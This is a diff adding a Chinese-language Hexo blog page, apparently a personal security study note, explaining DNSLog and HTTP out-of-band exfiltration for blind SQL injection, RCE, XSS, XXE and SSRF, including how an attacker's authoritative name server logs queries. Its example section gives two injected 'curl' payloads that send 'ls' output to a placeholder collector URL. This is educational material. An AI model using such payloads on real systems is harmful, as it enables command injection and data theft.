@@ -1,0 +1,1166 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/Y.png">
+  <link rel="icon" href="/img/Y.png">
+  
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#4F4F4F">
+  <meta name="author" content="Colourful">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="前言经常会遇到各种各样的无回显，之前最常用的就是写文件和弹shell，一直没怎么用过DNS外带，所以现在简单了解一下。 前置知识概述在打一些无回显盲注的时候因为需要频繁发送请求，有点网站就会配置waf阻止注入。所以利用DNSlog外带可以减少请求并且直接回显数据 适用场景：  SQL盲注：页面无回显，DNS 外带直接拖数据 无回显XSS 无回显RCE：验证命令是否真的执行了 无回显XXE 无回显S">
+<meta property="og:type" content="article">
+<meta property="og:title" content="DNSlog外带">
+<meta property="og:url" content="https://colourful228.github.io/2026/11/05/DNSlog%E5%A4%96%E5%B8%A6/index.html">
+<meta property="og:site_name" content="Colourful">
+<meta property="og:description" content="前言经常会遇到各种各样的无回显，之前最常用的就是写文件和弹shell，一直没怎么用过DNS外带，所以现在简单了解一下。 前置知识概述在打一些无回显盲注的时候因为需要频繁发送请求，有点网站就会配置waf阻止注入。所以利用DNSlog外带可以减少请求并且直接回显数据 适用场景：  SQL盲注：页面无回显，DNS 外带直接拖数据 无回显XSS 无回显RCE：验证命令是否真的执行了 无回显XXE 无回显S">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://colourful228.github.io/2026/11/05/DNSlog%E5%A4%96%E5%B8%A6/image-20261108165528561.png">
+<meta property="article:published_time" content="2026-11-05T02:52:43.000Z">
+<meta property="article:modified_time" content="2026-11-08T10:10:11.155Z">
+<meta property="article:author" content="Colourful">
+<meta property="article:tag" content="DNSlog外带">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://colourful228.github.io/2026/11/05/DNSlog%E5%A4%96%E5%B8%A6/image-20261108165528561.png">
+<meta name="twitter:creator" content="@Colourful">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>DNSlog外带 - Colourful</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1749284_5i9bdhy70f8.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/c/font_1736178_k526ubmyhba.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+  
+<link rel="stylesheet" href="/css/glassbg.css">
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"colourful228.github.io","root":"/","version":"1.9.8","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":true,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false},"umami":{"src":null,"website_id":null,"domains":null,"start_time":"2026-01-09T00:00:00.000Z","token":null,"api_server":null}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+  
+
+  
+
+  
+
+  
+
+  
+
+
+
+  
+<meta name="generator" content="Hexo 7.3.0"></head>
+
+
+<body><!-- hexo injector body_begin start --><div id="web_bg"></div><!-- hexo injector body_begin end -->
+
+    
+
+<style type="text/css">
+  /* ---------- 遮罩：背景与原有加载动画完全一致 ---------- */
+  #loading {
+    position: fixed;
+    top: 0;
+    left: 0;
+    right: 0;
+    bottom: 0;
+    height: 100%;
+    z-index: 99999999;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    overflow: hidden;
+    background-color: #172d4781;
+    -webkit-backdrop-filter: saturate(100%) blur(10px);
+    backdrop-filter: saturate(100%) blur(10px);
+    opacity: 1;
+    transition: opacity .25s ease;
+    will-change: opacity;
+  }
+
+  /* 淡出：原来 fadeout 类没有任何样式，这里补上真正的过渡 */
+  #loading.fadeout {
+    opacity: 0;
+    pointer-events: none;
+  }
+
+  /* ---------- 三环 3D 旋转 ---------- */
+  #loading .spinner-box {
+    position: relative;
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    background-color: transparent;
+  }
+
+  #loading .loader {
+    position: relative;
+    width: 64px;
+    height: 64px;
+    border-radius: 50%;
+    perspective: 800px;
+    transform: translateZ(0);
+  }
+
+  /* 环体后方淡影：浅色背景下也能看清白环（不参与 3D 变换，避开放平问题） */
+  #loading .loader::before {
+    content: "";
+    position: absolute;
+    inset: -18px;
+    border-radius: 50%;
+    background: radial-gradient(circle, rgba(23, 45, 71, .26) 0%, rgba(23, 45, 71, 0) 70%);
+    pointer-events: none;
+  }
+
+  #loading .loader .inner {
+    position: absolute;
+    box-sizing: border-box;
+    width: 100%;
+    height: 100%;
+    border-radius: 50%;
+    will-change: transform;
+  }
+
+  #loading .inner.one {
+    left: 0;
+    top: 0;
+    border-bottom: 3px solid #efeffa;
+    animation: rotate-one 1s linear infinite;
+  }
+
+  #loading .inner.two {
+    right: 0;
+    top: 0;
+    border-right: 3px solid #efeffa;
+    animation: rotate-two 1s linear infinite;
+  }
+
+  #loading .inner.three {
+    right: 0;
+    bottom: 0;
+    border-top: 3px solid #efeffa;
+    animation: rotate-three 1s linear infinite;
+  }
+
+  @keyframes rotate-one {
+    0% {
+      transform: rotateX(35deg) rotateY(-45deg) rotateZ(0deg);
+    }
+
+    100% {
+      transform: rotateX(35deg) rotateY(-45deg) rotateZ(360deg);
+    }
+  }
+
+  @keyframes rotate-two {
+    0% {
+      transform: rotateX(50deg) rotateY(10deg) rotateZ(0deg);
+    }
+
+    100% {
+      transform: rotateX(50deg) rotateY(10deg) rotateZ(360deg);
+    }
+  }
+
+  @keyframes rotate-three {
+    0% {
+      transform: rotateX(35deg) rotateY(55deg) rotateZ(0deg);
+    }
+
+    100% {
+      transform: rotateX(35deg) rotateY(55deg) rotateZ(360deg);
+    }
+  }
+
+  /* ---------- 文字 ---------- */
+  #loading .loading-word {
+    margin-top: 26px;
+    text-align: center;
+    color: #efeffa;
+    font-size: .95rem;
+    letter-spacing: .02em;
+    text-shadow: 0 1px 6px rgba(10, 22, 36, .45);
+    line-height: 1.5;
+  }
+
+  #loading .loading-title {
+    margin: 0 0 4px;
+    font-size: clamp(1.05rem, 4.2vw, 1.25rem);
+    font-weight: 500;
+  }
+
+  /* 移动端：环体略缩，避免文字被挤压换行 */
+  @media screen and (max-width: 480px) {
+    #loading .loader {
+      width: 56px;
+      height: 56px;
+    }
+
+    #loading .loading-word {
+      margin-top: 22px;
+      font-size: .9rem;
+    }
+  }
+
+  /* 尊重系统「减少动态效果」偏好 */
+  @media (prefers-reduced-motion: reduce) {
+    #loading .loader .inner {
+      animation: none;
+    }
+
+    #loading {
+      transition: none;
+    }
+  }
+</style>
+
+<!-- JS 被禁用时不要永远挡住页面 -->
+<noscript><style>#loading{display:none !important;}</style></noscript>
+
+<div id="loading">
+  <div class="spinner-box">
+    <div class="loader">
+      <div class="inner one"></div>
+      <div class="inner two"></div>
+      <div class="inner three"></div>
+    </div>
+    <div class="loading-word">
+      <p class="loading-title">Colourfulの小窝</p>
+      <span>Loading...</span>
+    </div>
+  </div>
+</div>
+
+<script>
+  (function () {
+    var loader = document.getElementById('loading');
+    if (!loader) return;
+
+    // 动画本身的最短展示时长（由 play_time 控制）
+    var MIN_SHOW = 300;
+    // 兜底：无论资源是否加载完，到点强制收尾，避免遮罩把整站挡死
+    var MAX_WAIT = 2500;
+    var startAt = Date.now();
+    var done = false;
+
+    function hide() {
+      if (done) return;
+      done = true;
+      var rest = Math.max(0, MIN_SHOW - (Date.now() - startAt));
+      setTimeout(function () {
+        loader.classList.add('fadeout');
+        setTimeout(function () {
+          loader.style.display = 'none';
+        }, 260);
+      }, rest);
+    }
+
+    if (document.readyState === 'complete') {
+      hide();
+    } else {
+      window.addEventListener('load', hide, false);
+      setTimeout(hide, MAX_WAIT);
+    }
+  })();
+</script>
+
+
+
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 100vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>Colourful的博客</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/posts/" target="_self">
+                <i class="iconfont icon-note"></i>
+                <span>文章</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+
+
+
+<div id="banner" class="banner" parallax=true
+     style="background: none; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="DNSlog外带"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-author" aria-hidden="true"></i>
+        Colourful
+      </span>
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2026-11-05 10:52" pubdate>
+          2026年11月5日 上午
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          858 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          8 分钟
+        
+      </span>
+    
+
+    
+    
+      
+        <span id="busuanzi_container_page_pv" style="display: none">
+          <i class="iconfont icon-eye" aria-hidden="true"></i>
+          <span id="busuanzi_value_page_pv"></span> 次
+        </span>
+        
+
+      
+    
+  </div>
+
+
+        
+      </div>
+
+      
+        <div class="scroll-down-bar">
+          <i class="iconfont icon-arrowdown"></i>
+        </div>
+      
+    </div>
+  </div>
+</div>
+
+
+<style>
+  /* 有视频的页面：全局背景层只保留视频，彻底移除静态背景图 */
+  #web_bg {
+    overflow: hidden;
+    background-image: none !important;
+  }
+
+  /* 视频全屏铺满整个页面（覆盖原静态背景位置） */
+  #web_bg video.banner-video {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100vw;
+    height: 100vh;
+    min-width: 100%;
+    min-height: 100%;
+    object-fit: cover;
+    z-index: 0;
+    opacity: 0;
+    transition: opacity 1.2s ease;
+  }
+
+  #web_bg video.banner-video.banner-video-ready {
+    opacity: 1;
+  }
+
+  /* 用户偏好减少动态效果时不播放视频，但也保持全屏、不露出静态图 */
+  @media (prefers-reduced-motion: reduce) {
+    #web_bg video.banner-video {
+      display: none;
+    }
+  }
+</style>
+<script>
+  (function () {
+    function injectBannerVideo() {
+      var webBg = document.getElementById("web_bg");
+      if (!webBg || webBg.querySelector("video.banner-video")) return;
+
+      // 移除静态背景图（backgroundize.js 会把它写成内联样式），只留视频
+      webBg.style.backgroundImage = "none";
+
+      var video = document.createElement("video");
+      video.className = "banner-video";
+      video.src = "/video/comment.mp4";
+      video.loop = true;
+      video.muted = true;       // 静音才能自动播放
+      video.autoplay = true;
+      video.setAttribute("playsinline", "");
+      video.setAttribute("preload", "auto");
+      video.setAttribute("aria-hidden", "true");
+
+      // 可以播放时淡入
+      video.addEventListener("canplay", function () {
+        video.classList.add("banner-video-ready");
+        var p = video.play();
+        if (p && p.catch) p.catch(function () {});
+      });
+
+      webBg.appendChild(video);
+    }
+
+    // 等待 load，确保 backgroundize.js 已先完成对 #web_bg 的处理，再覆盖为视频
+    if (document.readyState === "complete") {
+      injectBannerVideo();
+    } else {
+      window.addEventListener("load", injectBannerVideo);
+    }
+  })();
+</script>
+
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">DNSlog外带</h1>
+            
+              <p id="updated-time" class="note note-info" style="display: none">
+                
+                  
+                    本文最后更新于 2026-11-08T18:10:11+08:00
+                  
+                  
+
+                
+              </p>
+            
+            
+              <div class="markdown-body">
+                
+                <h1 id="前言"><a href="#前言" class="headerlink" title="前言"></a>前言</h1><p>经常会遇到各种各样的无回显，之前最常用的就是写文件和弹shell，一直没怎么用过<code>DNS</code>外带，所以现在简单了解一下。</p>
+<h1 id="前置知识"><a href="#前置知识" class="headerlink" title="前置知识"></a>前置知识</h1><h2 id="概述"><a href="#概述" class="headerlink" title="概述"></a>概述</h2><p>在打一些无回显盲注的时候因为需要频繁发送请求，有点网站就会配置waf阻止注入。所以利用<code>DNSlog</code>外带可以减少请求并且直接回显数据</p>
+<p><strong>适用场景：</strong></p>
+<ul>
+<li>SQL盲注：页面无回显，DNS 外带直接拖数据</li>
+<li>无回显XSS</li>
+<li>无回显RCE：验证命令是否真的执行了</li>
+<li>无回显XXE</li>
+<li>无回显SSRF：验证命令是否真的执行了</li>
+</ul>
+<h2 id="DNS"><a href="#DNS" class="headerlink" title="DNS"></a>DNS</h2><p>域名系统，将人类可读的域名转换为计算机可识别的IP地址系统</p>
+<h2 id="DNSLog"><a href="#DNSLog" class="headerlink" title="DNSLog"></a>DNSLog</h2><p>一类外带回显工具，可以理解为DNS的日志，DNS在解析的时候留下的域名和解析IP的记录</p>
+<p><strong>常见的DNSLog的工具：</strong></p>
+<ul>
+<li><a target="_blank" rel="noopener" href="http://ceye.io/">http://ceye.io</a></li>
+<li><a target="_blank" rel="noopener" href="http://www.dnslog.cn/%EF%BC%9A%E6%9C%80%E8%BD%BB%E9%87%8F%EF%BC%8CGET">http://www.dnslog.cn/：最轻量，GET</a> 子域名 + 刷新记录，一次性</li>
+<li><a target="_blank" rel="noopener" href="http://eyes.sh/dns/%EF%BC%9A%E5%90%8C%E6%97%B6%E8%AE%B0%E5%BD%95">http://eyes.sh/dns/：同时记录</a> DNS &#x2F; HTTP &#x2F; 请求详情，支持 API 查询，适合自动化</li>
+</ul>
+<h2 id="HTTP信道"><a href="#HTTP信道" class="headerlink" title="HTTP信道"></a>HTTP信道</h2><p>HTTP信道就是最常见的基于HTTP&#x2F;HTTPS协议建立的、用于在客户端和服务端之间传输请求和响应数据的逻辑通信信道</p>
+<p>同样HTTP信道也可以解决无回显RCE，通过在给定的URL后接入GET传参</p>
+<p>常用工具：<a target="_blank" rel="noopener" href="https://requestrepo.com/">https://requestrepo.com/</a></p>
+<p>示例</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs bash">?cmd=curl http://给定的URL /?1=`<span class="hljs-built_in">ls</span> /`   <span class="hljs-comment">#注意如果要编码的话,要加个 .</span><br>?cmd=curl http://给定的URL /?1=`<span class="hljs-built_in">ls</span> .|<span class="hljs-built_in">base64</span>`<br></code></pre></td></tr></table></figure>
+
+<h2 id="DNS信道"><a href="#DNS信道" class="headerlink" title="DNS信道"></a>DNS信道</h2><p>DNS信道可以说和HTTP信道类似。只是利用的协议不同，指的是客户端与 DNS 服务器之间，用于<strong>域名解析</strong>的通信通道，就是一种利用DNS协议传输数据的技术，DNS协议本质上是一个请求-响应协议，设计用于域名解析，就是把域名翻译成IP地址 </p>
+<h2 id="各级域名"><a href="#各级域名" class="headerlink" title="各级域名"></a>各级域名</h2><h3 id="根域名"><a href="#根域名" class="headerlink" title="根域名"></a>根域名</h3><p>域名后面隐藏的”.”，例如一个域名<code>www.baidu.com</code>，它完整得域名应该是<code>www.baidu.com.</code>，根域名就是最后得<code>.</code></p>
+<h3 id="顶级域TLD"><a href="#顶级域TLD" class="headerlink" title="顶级域TLD"></a>顶级域TLD</h3><p>域名系统中位于最右侧的部分，常见的如<code>.com</code>、<code>.cn</code>等等</p>
+<h1 id="DNSLog原理"><a href="#DNSLog原理" class="headerlink" title="DNSLog原理"></a>DNSLog原理</h1><h2 id="DNSLog外带原理"><a href="#DNSLog外带原理" class="headerlink" title="DNSLog外带原理"></a>DNSLog外带原理</h2><p>DNS在解析的时候会留下日志，将信息留在在高级域名中，传递到攻击者控制的服务器，从而实现数据的远程泄露</p>
+<h2 id="DNSLog回显原理"><a href="#DNSLog回显原理" class="headerlink" title="DNSLog回显原理"></a>DNSLog回显原理</h2><p>payload将查询结果直接拼接在要解析的域名中，之后触发解析，则会跳DNS查询依旧会按照正常的域名解析流程最终落到攻击者的权威NS服务器上，攻击者刷新日志面板时，看到查询记录时得到了那条被 拼接在payload中的数据，这样就是实现了数据的回显。</p>
+<p>利用<code>DNSLog</code>注入首先就需要一个可以配置的域名，比如<code>ceye.io</code>，然后可以通过代理商将<code>ceye.io</code>的<code>nameserver</code>设置为自己的服务器（这里就是指的“权威NS服务器”），然后再在服务器上配置号<code>DNS Serve</code>。这样所有<code>ceye.io</code>及其子域名的查询都会到我的服务器上，此时就可以实时监测域名查询请求了。</p>
+<p><img src="/2026/11/05/DNSlog%E5%A4%96%E5%B8%A6/image-20261108165528561.png" srcset="/img/loading.gif" lazyload alt="image-20261108165528561"></p>
+<p>注意图中的<code>127.0.0.1</code>只是最为占位符，可以是攻击者的NS服务器软件自己选择的响应值</p>
+
+                
+              </div>
+            
+            <hr/>
+            <div>
+              <div class="post-metas my-3">
+  
+    <div class="post-meta mr-3 d-flex align-items-center">
+      <i class="iconfont icon-category"></i>
+      
+
+<span class="category-chains">
+  
+  
+    
+      <span class="category-chain">
+        
+  <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/" class="category-chain-item">漏洞学习笔记</a>
+  
+  
+    <span>></span>
+    
+  <a href="/categories/%E6%BC%8F%E6%B4%9E%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/%E5%B0%8F%E7%9F%A5%E8%AF%86/" class="category-chain-item">小知识</a>
+  
+  
+
+  
+
+      </span>
+    
+  
+</span>
+
+    </div>
+  
+  
+    <div class="post-meta">
+      <i class="iconfont icon-tags"></i>
+      
+        <a href="/tags/DNSlog%E5%A4%96%E5%B8%A6/" class="print-no-link">#DNSlog外带</a>
+      
+    </div>
+  
+</div>
+
+
+              
+  
+
+  <div class="license-box my-3">
+    <div class="license-title">
+      <div>DNSlog外带</div>
+      <div>https://colourful228.github.io/2026/11/05/DNSlog外带/</div>
+    </div>
+    <div class="license-meta">
+      
+        <div class="license-meta-item">
+          <div>作者</div>
+          <div>Colourful</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>发布于</div>
+          <div>2026年11月5日</div>
+        </div>
+      
+      
+        <div class="license-meta-item license-meta-date">
+          <div>更新于</div>
+          <div>2026年11月8日</div>
+        </div>
+      
+      
+        <div class="license-meta-item">
+          <div>许可协议</div>
+          <div>
+            
+              
+              
+                <a class="print-no-link" target="_blank" href="https://creativecommons.org/licenses/by/4.0/">
+                  <span class="hint--top hint--rounded" aria-label="BY - 署名">
+                    <i class="iconfont icon-cc-by"></i>
+                  </span>
+                </a>
+              
+            
+          </div>
+        </div>
+      
+    </div>
+    <div class="license-icon iconfont"></div>
+  </div>
+
+
+
+              
+                <div class="post-prevnext my-3">
+                  <article class="post-prev col-6">
+                    
+                    
+                      <a href="/2026/11/27/Python%E5%9F%BA%E7%A1%80%E8%AF%AD%E6%B3%95/" title="Python基础语法">
+                        <i class="iconfont icon-arrowleft"></i>
+                        <span class="hidden-mobile">Python基础语法</span>
+                        <span class="visible-mobile">上一篇</span>
+                      </a>
+                    
+                  </article>
+                  <article class="post-next col-6">
+                    
+                    
+                      <a href="/2026/10/27/CC1%EF%BC%88TransformedMap%E7%89%88%EF%BC%89/" title="CC1（TransformedMap版）">
+                        <span class="hidden-mobile">CC1（TransformedMap版）</span>
+                        <span class="visible-mobile">下一篇</span>
+                        <i class="iconfont icon-arrowright"></i>
+                      </a>
+                    
+                  </article>
+                </div>
+              
+            </div>
+
+            
+  
+  
+    <article id="comments" lazyload>
+      
+    <div id="giscus" class="giscus"></div>
+    <script type="text/javascript">
+      Fluid.utils.loadComments('#giscus', function() {
+        var options = {"repo":"Colourful228/Blog_Disscussion","repo-id":"R_kgDOS4dBxQ","category":"Announcements","category-id":"DIC_kwDOS4dBxc4C_AjU","theme-light":"light","theme-dark":"dark","mapping":"pathname","reactions-enabled":1,"emit-metadata":0,"input-position":"bottom","lang":"zh-CN"};
+        var attributes = {};
+        for (let option in options) {
+          if (!option.startsWith('theme-')) {
+            var key = option.startsWith('data-') ? option : 'data-' + option;
+            attributes[key] = options[option];
+          }
+        }
+        var light = 'light';
+        var dark = 'dark';
+        window.GiscusThemeLight = light;
+        window.GiscusThemeDark = dark;
+        attributes['data-theme'] = document.documentElement.getAttribute('data-user-color-scheme') === 'dark' ? dark : light;
+        for (let attribute in attributes) {
+          var value = attributes[attribute];
+          if (value === undefined || value === null || value === '') {
+            delete attributes[attribute];
+          }
+        }
+        var s = document.createElement('script');
+        s.setAttribute('src', 'https://giscus.app/client.js');
+        s.setAttribute('crossorigin', 'anonymous');
+        for (let attribute in attributes) {
+          s.setAttribute(attribute, attributes[attribute]);
+        }
+        var ss = document.getElementsByTagName('script');
+        var e = ss.length > 0 ? ss[ss.length - 1] : document.head || document.documentElement;
+        e.parentNode.insertBefore(s, e.nextSibling);
+      });
+    </script>
+    <noscript>Please enable JavaScript to view the comments</noscript>
+
+
+    </article>
+  
+
+
+          </article>
+        </div>
+      </div>
+    </div>
+
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+  <aside class="sidebar" style="margin-left: -1rem">
+    <div id="toc">
+  <p class="toc-header">
+    <i class="iconfont icon-list"></i>
+    <span>目录</span>
+  </p>
+  <div class="toc-body" id="toc-body"></div>
+</div>
+
+
+
+  </aside>
+
+
+    </div>
+  </div>
+</div>
+
+
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+  
+
+
+
+
+
+
+
+    
+
+    
+      <a id="scroll-top-button" aria-label="TOP" href="#" role="button">
+        <i class="iconfont icon-arrowup" aria-hidden="true"></i>
+      </a>
+    
+
+    
+      <div class="modal fade" id="modalSearch" tabindex="-1" role="dialog" aria-labelledby="ModalLabel"
+     aria-hidden="true">
+  <div class="modal-dialog modal-dialog-scrollable modal-lg" role="document">
+    <div class="modal-content">
+      <div class="modal-header text-center">
+        <h4 class="modal-title w-100 font-weight-bold">搜索</h4>
+        <button type="button" id="local-search-close" class="close" data-dismiss="modal" aria-label="Close">
+          <span aria-hidden="true">&times;</span>
+        </button>
+      </div>
+      <div class="modal-body mx-3">
+        <div class="md-form mb-5">
+          <input type="text" id="local-search-input" class="form-control validate">
+          <label data-error="x" data-success="v" for="local-search-input">关键词</label>
+        </div>
+        <div class="list-group" id="local-search-result"></div>
+      </div>
+    </div>
+  </div>
+</div>
+
+    
+
+    
+  </main>
+
+  <footer>
+    <div class="footer-inner">
+    <div>
+        <span id="timeDate">正在载入天数...</span>
+        <span id="times">载入时分秒...</span>
+        <script>
+          var now = new Date();
+          function createtime(){
+            var grt= new Date("01/09/2026 00:00:00");
+            now.setTime(now.getTime()+250);
+            days = (now - grt ) / 1000 / 60 / 60 / 24;
+            dnum = Math.floor(days);
+            hours = (now - grt ) / 1000 / 60 / 60 - (24 * dnum);
+            hnum = Math.floor(hours);
+            if(String(hnum).length ==1 ){
+              hnum = "0" + hnum;
+            }
+            minutes = (now - grt ) / 1000 /60 - (24 * 60 * dnum) - (60 * hnum);
+            mnum = Math.floor(minutes);
+            if(String(mnum).length ==1 ){
+              mnum = "0" + mnum;
+            }
+            seconds = (now - grt ) / 1000 - (24 * 60 * 60 * dnum) - (60 * 60 * hnum) - (60 * mnum);
+            snum = Math.round(seconds);
+            if(String(snum).length ==1 ){
+              snum = "0" + snum;
+            }
+            document.getElementById("timeDate").innerHTML = "🚀已持续航行&nbsp"+dnum+"&nbsp天";
+            document.getElementById("times").innerHTML = hnum + "&nbsp时&nbsp" + mnum + "&nbsp分&nbsp" + snum + "&nbsp秒";
+          }
+          setInterval("createtime()",250);
+        </script>
+    </div>
+
+
+
+    <div class="footer-content">
+       <a href="https://hexo.io" target="_blank" rel="nofollow noopener"><span>Hexo</span></a> <i class="iconfont icon-love"></i> <a href="https://github.com/fluid-dev/hexo-theme-fluid" target="_blank" rel="nofollow noopener"><span>Fluid</span></a> 
+    </div>
+  
+  
+    <div class="statistics">
+  
+  
+
+  
+    
+      <span id="busuanzi_container_site_pv" style="display: none">
+        总访问量 
+        <span id="busuanzi_value_site_pv"></span>
+         次
+      </span>
+    
+    
+      <span id="busuanzi_container_site_uv" style="display: none">
+        总访客数 
+        <span id="busuanzi_value_site_uv"></span>
+         人
+      </span>
+    
+    
+
+  
+
+</div>
+
+  
+  
+</div>
+
+  </footer>
+
+  <!-- Scripts -->
+  
+  <script  src="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.js" ></script>
+  <link  rel="stylesheet" href="https://lib.baomitu.com/nprogress/0.2.0/nprogress.min.css" />
+
+  <script>
+    NProgress.configure({"showSpinner":false,"trickleSpeed":100})
+    NProgress.start()
+    window.addEventListener('load', function() {
+      NProgress.done();
+    })
+  </script>
+
+
+<script  src="https://lib.baomitu.com/jquery/3.6.4/jquery.min.js" ></script>
+<script  src="https://lib.baomitu.com/twitter-bootstrap/4.6.1/js/bootstrap.min.js" ></script>
+<script  src="/js/events.js" ></script>
+<script  src="/js/plugins.js" ></script>
+
+
+  <script  src="https://lib.baomitu.com/typed.js/2.0.12/typed.min.js" ></script>
+  <script>
+    (function (window, document) {
+      var typing = Fluid.plugins.typing;
+      var subtitle = document.getElementById('subtitle');
+      if (!subtitle || !typing) {
+        return;
+      }
+      var text = subtitle.getAttribute('data-typed-text');
+      
+        typing(text);
+      
+    })(window, document);
+  </script>
+
+
+
+
+  
+    <script  src="/js/img-lazyload.js" ></script>
+  
+
+
+
+
+  
+<script>
+  var relativeDate = function() {
+    var updatedTime = document.getElementById('updated-time');
+    if (updatedTime) {
+      var text = updatedTime.textContent;
